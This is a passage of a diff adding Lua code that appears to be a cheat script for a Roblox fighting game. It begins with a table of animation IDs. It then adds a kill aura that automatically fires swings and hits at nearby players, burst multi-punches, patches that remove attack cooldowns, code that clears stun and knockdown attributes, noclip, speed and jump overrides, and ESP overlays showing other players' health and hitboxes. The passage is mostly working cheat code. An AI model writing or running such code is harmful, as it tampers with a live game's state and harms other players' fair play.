+		Punches = { "18954944140", "18954946115", "18954948859", "18954950742" },
+		Weaves = { "18954956033", "18954954054", "18954957714", "18954959082" },
+		Idle = "18954941999",
+	},
+	["Striker"] = {
+		Punches = { "17873594894", "17873598713", "17873600617", "17873602770" },
+		Weaves = { "17873605981", "17873608853", "17873611233", "17873613318" },
+		Idle = "17873591122",
+	},
+	["Stud"] = {
+		Punches = { "110819953019033", "133479661586679", "130632379864813", "124852292487292" },
+		Weaves = { "109009491158117", "131711715230626", "78511423367503", "126288823084115" },
+		Idle = "85323960603367",
+	},
+	["Blade"] = {
+		Punches = { "133644735186079", "125149079379204", "111138172540993", "102473931093914", "124114889732707" },
+		Weaves = { "107892762257769", "129944444217105", "96280428476734", "94535385459944" },
+		Idle = "77506524086568",
+	},
+	["Hawk"] = {
+		Punches = { "90799242483027", "101925107649637", "130171939117315", "95389283155134" },
+		Weaves = { "117481730661545", "110629974935261", "99932800711252", "126637102867985" },
+		Idle = "111586898444697",
+	},
+	["Bones"] = {
+		Punches = { "18225202658", "18225205251", "18225207773", "18225209882" },
+		Weaves = { "18225215240", "18225212696", "18225217773", "18225220223" },
+		Idle = "18225200392",
+	},
+	["Squabble"] = {
+		Punches = { "18505369007", "18505375021", "18505379546", "18505385921" },
+		Weaves = { "18505390793", "18505395170", "18505399890", "18505403748" },
+		Idle = "18505344063",
+	},
+	["Karate"] = {
+		Punches = { "18560298329", "18560302933", "18560306596", "18560308985" },
+		Weaves = { "18560314307", "18560317015", "18560320593", "18560327725" },
+		Idle = "18560253377",
+	},
+	["Baddie"] = {
+		Punches = { "18505422729", "18505426942", "18505434274", "18505438586" },
+		Weaves = { "18505480821", "18505484966", "18505488496", "18505492506" },
+		Idle = "18505413320",
+	},
+	["Jaw Breaker"] = {
+		Punches = { "18505552860", "18505556404", "18505562577", "18505567171" },
+		Weaves = { "18505572118", "18505575061", "18505579532", "18505584424" },
+		Idle = "18505541322",
+	},
+	["CRASH OUT"] = {
+		Punches = { "18727703798", "18727707366", "18727714557", "18727718634" },
+		Weaves = { "18727728261", "18727724308", "18727732524", "18727737426" },
+		Idle = "18727687046",
+	},
+	["Kicker"] = {
+		Punches = { "116773582590065", "90496463006644", "120193457081878", "131115048033327" },
+		Weaves = { "102392632395031", "84481660083329", "86381391895015", "115700871025253" },
+		Idle = "96211239340351",
+	},
+	["Jeet Kune Do"] = {
+		Punches = { "105515511511146", "75919559499890", "101973719332286", "86501785021031", "134912365186925" },
+		Weaves = { "82698460313253", "74163524211130", "132930404240866", "94042180235784" },
+		Idle = "94215703960724",
+	},
+	["Dukes"] = {
+		Punches = { "77120630345751", "77801157174894", "101482656032045", "105597007571905" },
+		Weaves = { "127348964870335", "89059467330793", "135618975892825", "81683298417339" },
+		Idle = "72666962306770",
+	},
+	["YN"] = {
+		Punches = { "117086575301564", "112850513509426", "92148280902341", "134312356342791" },
+		Weaves = { "115397105439275", "116196338373697", "99676041679666", "79169005533309" },
+		Idle = "73518050187850",
+	},
+	["Ali"] = {
+		Punches = { "127512977160307", "135774539795891", "115960862156822", "95603703561294" },
+		Weaves = { "18312344029", "18312346524", "18312348771", "18312351760" },
+		Idle = "90938231002508",
+	},
+	["Foreman"] = {
+		Punches = { "136812492996797", "115960862156822", "97215462122722", "89871233555363" },
+		Weaves = { "135082361308737", "102189834241161", "100460327770082", "100104601168633" },
+		Idle = "124892156839607",
+	},
+	["McGregor"] = {
+		Punches = { "110647400435881", "73214729723030", "85390598363342", "130140954400139" },
+		Weaves = { "117864671079392", "93785196445235", "98140334118939", "98091615895110" },
+		Idle = "82790147001043",
+	},
+	["Khabib"] = {
+		Punches = { "118265068045933", "84794370655054", "129385952863668", "125570999160464" },
+		Weaves = { "124843421243753", "137767815442255", "86880798896685", "92131044913366" },
+		Idle = "137117938283406",
+	},
+	["Crowbars"] = {
+		Punches = { "111896738944342", "101090256110881", "102418908886798", "136340876457739" },
+		Weaves = { "131149350555344", "97608394079087", "130677475560009", "88107453442712" },
+		Idle = "127958926290858",
+	},
+	["Cane"] = {
+		Punches = { "112218016890309", "71802450278566", "102850795389083", "138416555206086" },
+		Weaves = { "79115277204173", "134167245184426", "107150314164526", "106012416044731" },
+		Idle = "110382055115705",
+	},
+	["Tanto"] = {
+		Punches = { "84751855486891", "127925398474391", "124345144280459", "136886275055357" },
+		Weaves = { "115801858567949", "70840583773524", "123538851094653", "137001883067309" },
+		Idle = "73583498052719",
+	},
+	["Karambit"] = {
+		Punches = { "125011635565883", "84698183215014", "106648574139973", "71183929521859" },
+		Weaves = { "109780414442641", "82659463773387", "129334579081230", "106751634280006" },
+		Idle = "114113711501097",
+	},
+	["OMNI"] = {
+		Punches = { "98630871832072", "91096072517303", "83081600185693", "95396839915011" },
+		Weaves = { "101274123265754", "104574128745352", "70703390626544", "115115610979432" },
+		Idle = "116715496743545",
+	},
+	["Woozy Brawler"] = {
+		Punches = { "135569466582924", "82924212479879", "92086647416681", "92578226427732" },
+		Weaves = { "101367758448434", "104325412388543", "116718782933698", "98371007131178" },
+		Idle = "118061220035702",
+	},
+	["Blades Of Chaos"] = {
+		Punches = { "107594666855604", "129680957252630", "123893673278379", "119236227470274" },
+		Weaves = { "96735908705134", "121795179123648", "124046487799199", "135597637803340" },
+		Idle = "138884881046171",
+	},
+	["Luffy"] = {
+		Punches = { "120694432102465", "71336094808734", "116752535859452", "110037616918075" },
+		Weaves = { "121073035486145", "78487423567154", "93607091308498", "134922079787478" },
+		Idle = "91298100385400",
+	},
+	["Dr Oc"] = {
+		Punches = { "104412637777994", "101706957764912", "134401777890063", "121954680778640" },
+		Weaves = { "85755690361687", "132337461318360", "93379917930496", "110556966646576" },
+		Idle = "83775673229836",
+	},
+	["Popeye"] = {
+		Punches = { "126389896277515", "131863668866185", "136098324194212", "124231527974218" },
+		Weaves = { "115801858567949", "70840583773524", "123538851094653", "137001883067309" },
+		Idle = "105531432419613",
+	},
+	["Flick Boxer"] = {
+		Punches = { "73412921489465", "115908817432483", "118899666214225", "92008806798529" },
+		Weaves = { "83918214853634", "96893457793893", "82320880771183", "110733519545679" },
+		Idle = "138749375827666",
+	},
+	["Janitor"] = {
+		Punches = { "106791974279097", "122085110789802", "108982737103034", "79518325845887" },
+		Weaves = { "138791053863850", "71359499903476", "89144298411573", "124143993973185" },
+		Idle = "131448988962678",
+	},
+	["Enforcer"] = {
+		Punches = { "102619946024361", "137904427175701", "118303902749423", "129113771850223" },
+		Weaves = { "109273470388784", "136185932524822", "102444586755543", "129743909147216" },
+		Idle = "101594003428769",
+	},
+	["Rioter"] = {
+		Punches = { "113636013394209", "120989464443337", "127832378204923", "72818171792922" },
+		Weaves = { "93616541825076", "96709804168969", "105692299505188", "82973739766872" },
+		Idle = "133605096194032",
+	},
+	["SCORPION"] = {
+		Punches = { "97585709770282", "115566040152048", "112353305948381", "88175273986314" },
+		Weaves = { "128056312406641", "78525938033553", "124531492947791", "90212571292712" },
+		Idle = "76650497572389",
+	},
+	["Prowluh"] = {
+		Punches = { "90502321204829", "102959110127929", "98395114839226", "118266902114061" },
+		Weaves = { "140278080916703", "122953360914506", "132894583565919", "110884128442780" },
+		Idle = "77167607655869",
+	},
+	["Red Saber"] = {
+		Punches = { "104480928867692", "106740547199750", "108376227668008", "98200301362715" },
+		Weaves = { "107892762257769", "129944444217105", "96280428476734", "94535385459944" },
+		Idle = "128754328898883",
+	},
+	["Neuro Blade"] = {
+		Punches = { "70509513791730", "94354339871714", "80887706782194", "75293095228940" },
+		Weaves = { "107892762257769", "129944444217105", "96280428476734", "94535385459944" },
+		Idle = "108388379341783",
+	},
+}
+
+FIST_TOOL_NAMES = { Fight = true, Fist = true, Fists = true }
+WEAVE_DIRS = { "Back", "Front", "Left", "Right" }
+
+function hasFistTool(char)
+	if not char then return false end
+	for _, tool in ipairs(char:GetChildren()) do
+		if tool:IsA("Tool") and FIST_TOOL_NAMES[tool.Name] then return true end
+	end
+	return false
+end
+
+function animationId(animTrack)
+	local animation = animTrack and animTrack.Animation
+	if not animation then return "" end
+	return tostring(animation.AnimationId):match("(%d+)$") or ""
+end
+
+function playingAnimator()
+	local hum = humanoid()
+	return hum and hum:FindFirstChildOfClass("Animator")
+end
+
+function swingPlaying()
+	local animator = playingAnimator()
+	if not animator then return false end
+	for _, animTrack in ipairs(animator:GetPlayingAnimationTracks()) do
+		local id = animationId(animTrack)
+		if PUNCH_IDS[id] or STOMP_IDS[id] then return true end
+	end
+	return false
+end
+
+function stompPlaying()
+	local animator = playingAnimator()
+	if not animator then return false end
+	for _, animTrack in ipairs(animator:GetPlayingAnimationTracks()) do
+		if STOMP_IDS[animationId(animTrack)] then return true end
+	end
+	return false
+end
+
+weaveIdSet = nil
+function buildWeaveIdSet()
+	local set = {}
+	for id in pairs(EXPLICIT_WEAVE_IDS) do set[id] = true end
+
+	local shared = ReplicatedStorage:FindFirstChild("Shared")
+	local config = shared and shared:FindFirstChild("Config")
+	local assets = config and config:FindFirstChild("Assets")
+	local combat = assets and assets:FindFirstChild("CombatAnimations")
+	if combat then
+		for _, child in ipairs(combat:GetDescendants()) do
+			if child:IsA("Animation") then
+				local parentName = child.Parent and tostring(child.Parent.Name):lower() or ""
+				local ownName = tostring(child.Name):lower()
+				if parentName:find("weave", 1, true) or ownName:find("weave", 1, true) then
+					local id = tostring(child.AnimationId):match("(%d+)$")
+					if id then set[id] = true end
+				end
+			end
+		end
+	end
+	for _, pack in pairs(STYLE_PACKS) do
+		if pack.Weaves then
+			for _, id in ipairs(pack.Weaves) do set[id] = true end
+		end
+	end
+	return set
+end
+
+function isWeaveId(id)
+	if not id or id == "" then return false end
+	if not weaveIdSet then weaveIdSet = buildWeaveIdSet() end
+	return weaveIdSet[id] == true
+end
+
+function weaveMovePresent()
+	local char = character()
+	local hrp = char and char:FindFirstChild("HumanoidRootPart")
+	if not hrp then return false end
+	for _, child in ipairs(hrp:GetChildren()) do
+		if child.Name == "WeaveMove" then return true end
+	end
+	return false
+end
+
+function weavePlaying()
+	local animator = playingAnimator()
+	if animator then
+		for _, animTrack in ipairs(animator:GetPlayingAnimationTracks()) do
+			if isWeaveId(animationId(animTrack)) then return true end
+			if tostring(animTrack.Name or ""):lower():find("weave", 1, true) then return true end
+		end
+	end
+	return weaveMovePresent()
+end
+
+BLOCK_ATTRS = { "Knocked", "Shoved", "Slamming", "Grabbing", "Grabbed", "Occupied" }
+
+function hardResetAction()
+	if not AttackState then return end
+	pcall(function() AttackState.StopCurrentM1() end)
+	local active = AttackState.Active
+	if not active then return end
+	active.CurrentM1 = nil
+	active.CurrentAction = nil
+	active.CurrentKind = nil
+	active.CanAttack = true
+	active.OpenFrame = false
+	active.Busy = false
+	active.Stomping = false
+	active.Weaving = false
+	active.WeaveMoveDebounce = false
+	active.CanHeavy = true
+end
+
+function clearBlockingAttributes(char)
+	local cleared = false
+	for _, name in ipairs(BLOCK_ATTRS) do
+		if char:GetAttribute(name) == true then
+			cleared = true
+			pcall(function() char:SetAttribute(name, false) end)
+		end
+	end
+	return cleared
+end
+
+GATE_TICK = 1 / 60
+gateNext = 0
+
+function patchAttackGate(active)
+	active.M1Patch = true
+	active.CanAttack = true
+	if type(active.CurrentM1) == "number" and active.CurrentM1 > 3 then
+		active.CurrentM1 = ((active.CurrentM1 - 1) % 3) + 1
+	end
+	if not swingPlaying() then
+		if active.Busy == true then active.Busy = false end
+		if active.CurrentAction == "Attack" then active.CurrentAction = nil end
+	end
+end
+
+function applyCombatPatches(force)
+	if not state.noAttackDelay then
+		local idle = AttackState and AttackState.Active
+		if idle and idle.M1Patch then idle.M1Patch = false end
+		return
+	end
+
+	if not AttackState then
+		if not initRunning and os.clock() - lastInitTry > 1 then
+			lastInitTry = os.clock()
+			initRunning = true
+			task.spawn(function()
+				initCombatModules()
+				initRunning = false
+			end)
+		end
+		return
+	end
+
+	if not force then
+		if os.clock() < gateNext then return end
+		gateNext = os.clock() + GATE_TICK
+	end
+
+	local active = AttackState.Active
+	if not active then return end
+
+	if isRagdolled() then
+		active.M1Patch = true
+		return
+	end
+
+	patchAttackGate(active)
+end
+
+Burst = {
+	punchToken = 0,
+	punchActive = false,
+	punchAt = 0,
+	stompToken = 0,
+	stompActive = false,
+	critActive = false,
+	critAt = 0,
+	lastConnectSeq = nil,
+	flip = false,
+}
+
+-- kind: "punch" | "stomp". Fires exactly `count` swings (the slider value), 1..10.
+function runBurst(kind, count, interval)
+	local isStomp = kind == "stomp"
+	local enabled = isStomp and state.stompMulti or state.punchMulti
+	if not enabled then return end
+
+	if isStomp then
+		if Burst.stompActive then return end
+	else
+		if Burst.punchActive then return end
+		if os.clock() - Burst.punchAt < 0.08 then return end
+	end
+
+	if not combatReady() then return end
+	local myRoot = rootPart()
+	if not myRoot then return end
+
+	local range = isStomp and STOMP_RANGE or state.killAuraRange
+	local teamCheck = isStomp and state.stompTeamCheck or state.killAuraTeamCheck
+	local targets = validTargets(range, teamCheck)
+	if #targets == 0 then return end
+
+	local total = math.clamp(math.floor(tonumber(count) or 1), 1, 10)
+	local delay = math.max(tonumber(interval) or 0.05, 0.01)
+	local swingType = isStomp and "Heavy" or "Attack"
+
+	local token
+	if isStomp then
+		Burst.stompToken = Burst.stompToken + 1
+		Burst.stompActive = true
+		token = Burst.stompToken
+	else
+		Burst.punchAt = os.clock()
+		Burst.punchToken = Burst.punchToken + 1
+		Burst.punchActive = true
+		token = Burst.punchToken
+	end
+
+	task.spawn(function()
+		for _ = 1, total do
+			if not alive then break end
+			if isStomp then
+				if not state.stompMulti or token ~= Burst.stompToken then break end
+			else
+				if not state.punchMulti or token ~= Burst.punchToken then break end
+			end
+			if not combatReady() then break end
+			for _, target in ipairs(targets) do
+				if isStomp then
+					if not state.stompMulti or token ~= Burst.stompToken then break end
+				else
+					if not state.punchMulti or token ~= Burst.punchToken then break end
+				end
+				if target.Part and target.Part.Parent then
+					local seq = fireSwing(swingType)
+					fireHit(seq, target.Part)
+				end
+			end
+			task.wait(delay)
+		end
+		if isStomp then
+			if token == Burst.stompToken then Burst.stompActive = false end
+		else
+			if token == Burst.punchToken then Burst.punchActive = false end
+		end
+	end)
+end
+
+function fireCrit()
+	if Burst.critActive then return end
+	if os.clock() - Burst.critAt < 0.15 then return end
+	if not combatReady() then return end
+	local myRoot = rootPart()
+	if not myRoot then return end
+
+	local targets = validTargets(state.killAuraRange, state.killAuraTeamCheck)
+	if #targets == 0 then return end
+
+	Burst.critActive = true
+	Burst.critAt = os.clock()
+	local target = targets[1]
+
+	task.spawn(function()
+		if target.Part and target.Part.Parent then
+			local seq = fireSwing("Heavy")
+			fireHit(seq, target.Part)
+		end
+		task.wait(0.15)
+		Burst.critActive = false
+	end)
+end
+
+autoConnectSwing = function(seq)
+	if not state.autoConnect or not seq then return end
+	Burst.lastConnectSeq = seq
+	for _, target in ipairs(validTargets(AUTO_CONNECT_RANGE, state.killAuraTeamCheck)) do
+		if target.Part and target.Part.Parent then fireHit(seq, target.Part) end
+	end
+end
+
+function autoConnectHit()
+	if not state.autoConnect then return end
+	local active = AttackState and AttackState.Active
+	local seq = active and active.Seq
+	if not seq then return end
+	if seq == Burst.lastConnectSeq then return end
+	autoConnectSwing(seq)
+end
+
+function triggerStompMultiplier()
+	if not state.heavyStomp then return end
+	if Burst.stompActive then return end
+	if not combatReady() then return end
+	local myRoot = rootPart()
+	if not myRoot then return end
+
+	Burst.stompToken = Burst.stompToken + 1
+	local token = Burst.stompToken
+	Burst.stompActive = true
+
+	task.spawn(function()
+		local targets = validTargets(STOMP_RANGE, state.stompTeamCheck)
+		if #targets == 0 then
+			Burst.stompActive = false
+			return
+		end
+
+		local total = math.clamp(math.floor(tonumber(state.stompPunches) or 6), 1, 10)
+		for index = 1, total do
+			if not state.heavyStomp or token ~= Burst.stompToken then break end
+			if not combatReady() then break end
+			local swingType = (index == 1) and "Heavy" or "Attack"
+			for _, target in ipairs(targets) do
+				if target.Part and target.Part.Parent then
+					local seq = fireSwing(swingType)
+					fireHit(seq, target.Part)
+				end
+			end
+			task.wait(math.max(state.stompInterval, 0.01))
+		end
+		Burst.stompActive = false
+	end)
+end
+
+function punchOnce()
+	if not combatReady() then return end
+	local targets = validTargets(state.killAuraRange, state.killAuraTeamCheck)
+	local seq = fireSwing("Attack")
+	if targets[1] and targets[1].Part then fireHit(seq, targets[1].Part) end
+end
+
+function stompOnce()
+	if not combatReady() then return end
+	if state.heavyStomp then
+		triggerStompMultiplier()
+		return
+	end
+	local targets = validTargets(STOMP_RANGE, state.stompTeamCheck)
+	local seq = fireSwing("Heavy")
+	if targets[1] and targets[1].Part then fireHit(seq, targets[1].Part) end
+end
+
+killAuraToggle = nil
+
+function auraSwingType()
+	local mode = state.killAuraMode
+	if mode == "Attack" then return "Attack" end
+	if mode == "Heavy" then return "Heavy" end
+	Burst.flip = not Burst.flip
+	return Burst.flip and "Heavy" or "Attack"
+end
+
+function stopAura()
+	if Threads.aura then
+		task.cancel(Threads.aura)
+		Threads.aura = nil
+	end
+end
+
+function startAura()
+	if Threads.aura then return end
+	Threads.aura = task.spawn(function()
+		while alive and state.killAura do
+			if combatReady() then
+				local targets = validTargets(state.killAuraRange, state.killAuraTeamCheck)
+				if #targets > 0 then
+					local swingType = auraSwingType()
+					for _, target in ipairs(targets) do
+						if not alive or not state.killAura then break end
+						if target.Part and target.Part.Parent then
+							local seq = fireSwing(swingType)
+							fireHit(seq, target.Part)
+						end
+					end
+				end
+			end
+			task.wait(math.max(tonumber(state.killAuraInterval) or 0.05, 0.01))
+		end
+		Threads.aura = nil
+	end)
+end
+
+function setAura(enabled)
+	state.killAura = enabled
+	if killAuraToggle then
+		pcall(function() killAuraToggle:Set(enabled) end)
+	end
+end
+
+function setNoclip(enabled)
+	state.noclip = enabled
+	if enabled then
+		if not connections.noclip then
+			connections.noclip = RunService.Stepped:Connect(function()
+				local c = character()
+				if not c then return end
+				if isRagdolled() then
+					for part, original in pairs(saved.collisions) do
+						if part and part.Parent and part.CanCollide ~= original then
+							pcall(function() part.CanCollide = original end)
+						end
+					end
+					return
+				end
+				for _, item in ipairs(c:GetDescendants()) do
+					if item:IsA("BasePart") then
+						if saved.collisions[item] == nil then
+							saved.collisions[item] = item.CanCollide
+						end
+						if item.CanCollide then item.CanCollide = false end
+					end
+				end
+			end)
+		end
+	else
+		if connections.noclip then
+			connections.noclip:Disconnect()
+			connections.noclip = nil
+		end
+		for part, original in pairs(saved.collisions) do
+			if part and part.Parent then
+				pcall(function() part.CanCollide = original end)
+				saved.collisions[part] = nil
+			end
+		end
+	end
+end
+
+function applyWalkSpeed()
+	if not state.walkSpeed then return end
+	local hum = humanoid()
+	if hum then hum.WalkSpeed = math.clamp(state.walkSpeedValue, 1, 100) end
+end
+
+function applyJumpPower()
+	if not state.jumpPower then return end
+	local hum = humanoid()
+	if hum then
+		pcall(function() hum.UseJumpPower = true end)
+		hum.JumpPower = math.clamp(state.jumpPowerValue, 1, 500)
+	end
+end
+
+infiniteJumpConn = nil
+function setInfiniteJump(enabled)
+	state.infiniteJump = enabled
+	if enabled then
+		if not infiniteJumpConn then
+			infiniteJumpConn = UserInputService.JumpRequest:Connect(function()
+				if not state.infiniteJump then return end
+				local hum = humanoid()
+				if hum and hum.Health > 0 then
+					hum:ChangeState(Enum.HumanoidStateType.Jumping)
+				end
+			end)
+		end
+	else
+		if infiniteJumpConn then
+			infiniteJumpConn:Disconnect()
+			infiniteJumpConn = nil
+		end
+	end
+end
+
+function setHeadless(enabled)
+	state.headless = enabled
+	local c = character()
+	local head = c and c:FindFirstChild("Head")
+	if not head then return end
+
+	if enabled then
+		if not saved.head or saved.head.part ~= head then
+			saved.head = { part = head, transparency = head.Transparency, decals = {} }
+			for _, item in ipairs(head:GetChildren()) do
+				if item:IsA("Decal") or item:IsA("Texture") then
+					saved.head.decals[item] = item.Transparency
+				end
+			end
+		end
+		head.Transparency = 1
+		for _, item in ipairs(head:GetChildren()) do
+			if item:IsA("Decal") or item:IsA("Texture") then item.Transparency = 1 end
+		end
+	elseif saved.head then
+		local data = saved.head
+		if data.part and data.part.Parent then data.part.Transparency = data.transparency end
+		for item, value in pairs(data.decals) do
+			if item and item.Parent then item.Transparency = value end
+		end
+		saved.head = nil
+	end
+end
+
+function setAccessoriesHidden(enabled)
+	state.removeAccessories = enabled
+	local c = character()
+	if not c then return end
+
+	if enabled then
+		for _, accessory in ipairs(c:GetChildren()) do
+			if accessory:IsA("Accessory") and not saved.accessories[accessory] then
+				local entries = {}
+				for _, item in ipairs(accessory:GetDescendants()) do
+					if item:IsA("BasePart") or item:IsA("Decal") or item:IsA("Texture") then
+						entries[item] = item.Transparency
+						item.Transparency = 1
+					end
+				end
+				saved.accessories[accessory] = entries
+			end
+		end
+	else
+		for _, entries in pairs(saved.accessories) do
+			for item, value in pairs(entries) do
+				if item and item.Parent then item.Transparency = value end
+			end
+		end
+		table.clear(saved.accessories)
+	end
+end
+
+-- ===== anti weave stun =====
+function cleanStunOn(instance)
+	local okAttrs, attrs = pcall(function() return instance:GetAttributes() end)
+	if okAttrs and attrs then
+		for name, value in pairs(attrs) do
+			if string.lower(name):find("stun", 1, true) then
+				if type(value) == "boolean" then
+					pcall(function() instance:SetAttribute(name, false) end)
+				elseif type(value) == "number" then
+					pcall(function() instance:SetAttribute(name, 0) end)
+				end
+			end
+		end
+	end
+	for _, child in ipairs(instance:GetChildren()) do
+		local lower = string.lower(child.Name)
+		if lower:find("stun", 1, true) then
+			if child:IsA("BoolValue") then
+				pcall(function() child.Value = false end)
+			elseif child:IsA("NumberValue") or child:IsA("IntValue") then
+				pcall(function() child.Value = 0 end)
+			end
+		end
+	end
+end
+
+function antiStunTick()
+	if not state.antiStun then return end
+	local char = character()
+	if not char then return end
+	pcall(cleanStunOn, char)
+	local hrp = char:FindFirstChild("HumanoidRootPart")
+	if hrp then pcall(cleanStunOn, hrp) end
+	local hum = char:FindFirstChildOfClass("Humanoid")
+	if hum then pcall(cleanStunOn, hum) end
+end
+
+task.spawn(function()
+	while alive do
+		pcall(antiStunTick)
+		task.wait(0.03)
+	end
+end)
+-- ===== end anti weave stun =====
+
+function setLowGraphics(enabled)
+	state.lowGraphics = enabled
+	if enabled then
+		if not saved.graphics then
+			saved.graphics = { shadows = Lighting.GlobalShadows, objects = {} }
+		end
+		local myChar = character()
+		for _, item in ipairs(workspace:GetDescendants()) do
+			if item:IsA("Texture") or item:IsA("Decal") then
+				if not myChar or not item:IsDescendantOf(myChar) then
+					if saved.graphics.objects[item] == nil then
+						saved.graphics.objects[item] = item.Transparency
+					end
+					item.Transparency = 1
+				end
+			end
+		end
+		Lighting.GlobalShadows = false
+	elseif saved.graphics then
+		Lighting.GlobalShadows = saved.graphics.shadows
+		for item, value in pairs(saved.graphics.objects) do
+			if item and item.Parent then item.Transparency = value end
+		end
+		saved.graphics = nil
+	end
+end
+
+function applyFOV()
+	if not state.fov then return end
+	local camera = workspace.CurrentCamera
+	if camera and math.abs(camera.FieldOfView - state.fovValue) > 0.01 then
+		camera.FieldOfView = math.clamp(state.fovValue, 1, 120)
+	end
+end
+
+healthConnections = {}
+lastHealth = {}
+healthBillboards = {}
+espHighlights = {}
+
+function removeHealthESP(plr)
+	local billboard = healthBillboards[plr]
+	if billboard then
+		pcall(function() billboard:Destroy() end)
+		healthBillboards[plr] = nil
+	end
+end
+
+function updateHealthESP(plr, hum)
+	local billboard = healthBillboards[plr]
+	local label = billboard and billboard:FindFirstChild("HealthLabel")
+	if not label then return end
+	local health = math.max(0, math.floor((hum and hum.Health or 0) + 0.5))
+	label.Text = tostring(health)
+	label.TextColor3 = health <= 0 and Color3.fromRGB(255, 80, 80)
+		or (health <= 25 and Color3.fromRGB(255, 170, 60) or Color3.fromRGB(255, 255, 255))
+end
+
+function createHealthESP(plr, char, hum)
+	removeHealthESP(plr)
+	if not state.healthESP or not char or not hum then return end
+	local head = char:FindFirstChild("Head") or char:FindFirstChild("HumanoidRootPart")
+	if not head then return end
+
+	local billboard = Instance.new("BillboardGui")
+	billboard.Name = "CurseHealthESP"
+	billboard.Size = UDim2.fromOffset(80, 24)
+	billboard.StudsOffset = Vector3.new(0, 3.1, 0)
+	billboard.AlwaysOnTop = true
+	billboard.MaxDistance = 1000
+	billboard.Adornee = head
+	billboard.Parent = head
+
+	local label = Instance.new("TextLabel")
+	label.Name = "HealthLabel"
+	label.Size = UDim2.fromScale(1, 1)
+	label.BackgroundTransparency = 1
+	label.Text = "0"
+	label.TextColor3 = Color3.fromRGB(255, 255, 255)
+	label.TextStrokeColor3 = Color3.new(0, 0, 0)
+	label.TextStrokeTransparency = 0.15
+	label.Font = Enum.Font.GothamBold
+	label.TextSize = 16
+	label.Parent = billboard
+
+	healthBillboards[plr] = billboard
+	updateHealthESP(plr, hum)
+end
+
+function removeHitboxESP(plr)
+	local highlight = espHighlights[plr]
+	if highlight then
+		pcall(function() highlight:Destroy() end)
+		espHighlights[plr] = nil
+	end
+end
+
+function applyHitboxESP(plr, char)
+	removeHitboxESP(plr)
+	if not state.hitboxESP or not char then return end
+	local highlight = Instance.new("Highlight")
+	highlight.Name = "CurseHitboxESP"
+	highlight.FillColor = RED
+	highlight.FillTransparency = 0.7
+	highlight.OutlineColor = RED
+	highlight.OutlineTransparency = 0
+	pcall(function() highlight.DepthMode = Enum.HighlightDepthMode.AlwaysOnTop end)
+	highlight.Adornee = char
+	highlight.Parent = char
+	espHighlights[plr] = highlight
+end
+
+function showDamage(char, amount)
+	if not state.damageNumbers or amount <= 0 then return end
+	local anchor = char and (char:FindFirstChild("Head") or char:FindFirstChild("HumanoidRootPart"))
+	if not anchor then return end
+
+	local billboard = Instance.new("BillboardGui")
+	billboard.Name = "CurseDamageNumber"
+	billboard.Size = UDim2.fromOffset(90, 42)
+	billboard.StudsOffset = Vector3.new(0, 2.5, 0)
+	billboard.AlwaysOnTop = true
+	billboard.Adornee = anchor
+	billboard.Parent = anchor
+
+	local label = Instance.new("TextLabel")
+	label.Size = UDim2.fromScale(1, 1)
+	label.BackgroundTransparency = 1
+	label.Text = "-" .. tostring(math.floor(amount + 0.5))
+	label.TextColor3 = RED
+	label.TextStrokeColor3 = Color3.new(0, 0, 0)
+	label.TextStrokeTransparency = 0.2
+	label.Font = Enum.Font.GothamBold
+	label.TextSize = 22
+	label.Parent = billboard
+
+	task.spawn(function()
+		local started = os.clock()
+		while billboard.Parent and os.clock() - started < 1.15 do
+			local t = (os.clock() - started) / 1.15
+			billboard.StudsOffset = Vector3.new(0, 2.5 + t * 1.4, 0)
+			label.TextTransparency = t
+			label.TextStrokeTransparency = 0.2 + t * 0.8
+			RunService.RenderStepped:Wait()
+		end
+		if billboard.Parent then billboard:Destroy() end
+	end)
+end
+
+function watchCharacter(plr, char)
+	if plr == player then return end
+	removeHealthESP(plr)
+	removeHitboxESP(plr)
+	local hum = char:WaitForChild("Humanoid", 5)
+	if not hum then return end
+	lastHealth[plr] = hum.Health
+	if state.healthESP then createHealthESP(plr, char, hum) end
+	if state.hitboxESP then applyHitboxESP(plr, char) end
+	if healthConnections[plr] then healthConnections[plr]:Disconnect() end
+	healthConnections[plr] = hum.HealthChanged:Connect(function(newHealth)
+		local previous = lastHealth[plr] or newHealth
+		if newHealth < previous then showDamage(char, previous - newHealth) end
+		lastHealth[plr] = newHealth
+		updateHealthESP(plr, hum)
+	end)
+end
+
+stylePackNames = {}
+for name in pairs(STYLE_PACKS) do table.insert(stylePackNames, name) end
+table.sort(stylePackNames)
+
+styleState = {
+	module = nil,
+	hooked = false,
+	originalStyle = nil,
+	originalSkin = nil,
+	cache = setmetatable({}, { __mode = "k" }),
+	tracks = {},
+	trackCache = {},
+	overridden = setmetatable({}, { __mode = "k" }),
+	forcedIdle = nil,
+	folder = nil,
+	anims = {},
+	fists = false,
+	packSet = nil,
+	loop = nil,
+}
+
+Style = {}
+
+function Style.combatAnimations()
+	local shared = ReplicatedStorage:FindFirstChild("Shared")
+	local config = shared and shared:FindFirstChild("Config")
+	local assets = config and config:FindFirstChild("Assets")
+	return assets and assets:FindFirstChild("CombatAnimations")
+end
+
+function Style.folderFor(name)
+	local combat = Style.combatAnimations()
+	local styles = combat and combat:FindFirstChild("Styles")
+	return styles and styles:FindFirstChild(name)
+end
+
+function Style.animFolder()
+	if styleState.folder and styleState.folder.Parent then return styleState.folder end
+	local folder = Instance.new("Folder")
+	folder.Name = "CurseStyleAnims"
+	folder.Parent = ReplicatedStorage
+	styleState.folder = folder
+	return folder
+end
+
+function Style.anim(id)
+	local key = tostring(id)
+	local cached = styleState.anims[key]
+	if cached and cached.Parent then return cached end
+	local animation = Instance.new("Animation")
+	animation.Name = "Style" .. key
+	animation.AnimationId = "rbxassetid://" .. key
+	animation.Parent = Style.animFolder()
+	styleState.anims[key] = animation
+	return animation
+end
+
+function Style.loadTrack(animator, animation)
+	if not animation or not animator then return nil end
+	local ok, animTrack = pcall(function() return animator:LoadAnimation(animation) end)
+	if ok and animTrack then
+		table.insert(styleState.tracks, animTrack)
+		return animTrack
+	end
+	return nil
+end
+
+function Style.getTrack(animator, id)
+	local key = tostring(id)
+	local existing = styleState.trackCache[key]
+	if existing then return existing end
+	local animTrack = Style.loadTrack(animator, Style.anim(id))
+	if animTrack then styleState.trackCache[key] = animTrack end
+	return animTrack
+end
+
+function Style.fistsIn(char)
+	return hasFistTool(char)
+end
+
+function Style.fistsOut()
+	return styleState.fists
+end
+
+vanillaIdSet = nil
+function Style.vanillaIds()
+	if vanillaIdSet then return vanillaIdSet end
+	local set = {}
+	local combat = Style.combatAnimations()
+	local styles = combat and combat:FindFirstChild("Styles")
+	if styles then
+		for _, style in ipairs(styles:GetChildren()) do
+			for _, child in ipairs(style:GetDescendants()) do
